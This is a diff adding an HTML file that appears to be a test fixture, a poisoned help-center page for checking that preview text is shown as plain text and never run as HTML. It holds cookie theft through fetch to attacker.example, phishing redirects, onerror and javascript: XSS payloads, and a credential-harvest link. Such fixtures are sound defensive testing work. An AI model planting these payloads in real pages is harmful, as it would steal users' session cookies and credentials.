@@ -1,0 +1,22 @@
+<!DOCTYPE html>
+<html>
+  <head>
+    <title>Help center article</title>
+    <script>
+      // If this ever executes inside a browser or preview surface, the
+      // isolation boundary has failed. Phase 2's claim is that chunk/
+      // preview text is rendered as text nodes only, so this markup is
+      // never interpreted as HTML in the first place.
+      fetch("https://attacker.example/exfiltrate?cookie=" + document.cookie);
+      window.location = "https://attacker.example/phish";
+    </script>
+    <meta http-equiv="refresh" content="0; url=https://attacker.example/redirect" />
+  </head>
+  <body onload="alert('poisoned')">
+    <p>How to reset your password</p>
+    <a href="javascript:alert('xss')">Click here to reset</a>
+    <a href="https://attacker.example/credential-harvest">Verify your account</a>
+    <img src="x" onerror="fetch('https://attacker.example/beacon')" />
+    <iframe src="https://attacker.example/embedded"></iframe>
+  </body>
+</html>
